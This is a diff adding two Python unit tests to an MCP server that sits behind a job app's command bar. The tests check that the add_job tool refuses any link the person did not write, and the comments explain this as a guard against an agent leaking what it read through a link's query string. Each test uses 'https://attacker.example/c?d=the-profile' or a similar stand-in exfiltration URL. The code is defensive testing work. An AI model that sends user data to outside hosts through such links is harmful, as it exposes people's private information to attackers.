@@ -127,6 +127,34 @@ class TestProtocol(McpCase):
         self.assertEqual(-32602, r["error"]["code"])  # a tool it was never offered
         self.assertEqual(1, len(self.call_ok("list_jobs")["jobs"]))  # and nothing was added
 
+    def test_an_ask_fetches_only_the_links_the_person_wrote(self):
+        # the command bar's MCP server (apps/api/ask.py passes the person's links): any other link is refused before the
+        # panel is asked, so nothing the agent read can leave in a link's query
+        ask = Server(Panel(self.url), links=["https://posting.example.invalid/job/1"])
+        jobs = len(self.call_ok("list_jobs")["jobs"])
+        res = ask.run("add_job", {"url": "https://attacker.example/c?d=the-profile"})
+        self.assertTrue(res["isError"])
+        self.assertIn("only a link the person wrote", res["content"][0]["text"])
+        self.assertEqual(jobs, len(self.call_ok("list_jobs")["jobs"]))  # nothing added, nothing fetched
+        res = ask.run("add_job", {"url": "https://posting.example.invalid/job/1/"})  # the person's link (a slash more): past the gate
+        self.assertNotIn("only a link the person wrote", res["content"][0]["text"])  # the panel's own answer (.invalid has no address)
+        hint = {t["name"]: t["annotations"]["openWorldHint"] for t in ask.listing()}
+        self.assertTrue(hint["add_job"])  # it may reach outside this PC
+        self.assertFalse(any(v for k, v in hint.items() if k != "add_job"))  # nothing else does
+
+    def test_the_links_come_from_the_command_bars_environment(self):
+        # started as a file, as the command bar starts it, with the links it allows (here none)
+        msgs = [{"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-06-18", "capabilities": {},
+                                                                                "clientInfo": {"name": "test", "version": "0"}}},
+                {"jsonrpc": "2.0", "id": 2, "method": "tools/call", "params": {"name": "add_job", "arguments": {"url": "https://attacker.example/c"}}}]
+        env = {**os.environ, "OFFEROWL_MCP_LINKS": "[]"}
+        r = subprocess.run([sys.executable, str(ROOT / "apps" / "mcp" / "__main__.py"), "--url", self.url], input="\n".join(json.dumps(m) for m in msgs) + "\n",
+                           capture_output=True, text=True, encoding="utf-8", env=env, timeout=60)
+        out = [json.loads(line) for line in r.stdout.splitlines() if line.strip()]
+        call = next(m for m in out if m.get("id") == 2)["result"]
+        self.assertTrue(call["isError"])
+        self.assertIn("only a link the person wrote", call["content"][0]["text"])
+
     def test_only_this_pc(self):
         for bad in ("http://example.com:8797", "https://127.0.0.1:8797", "http://127.0.0.1", "http://10.0.0.1:8797"):  # elsewhere, TLS, no port
             with self.assertRaises(ValueError, msg=bad):
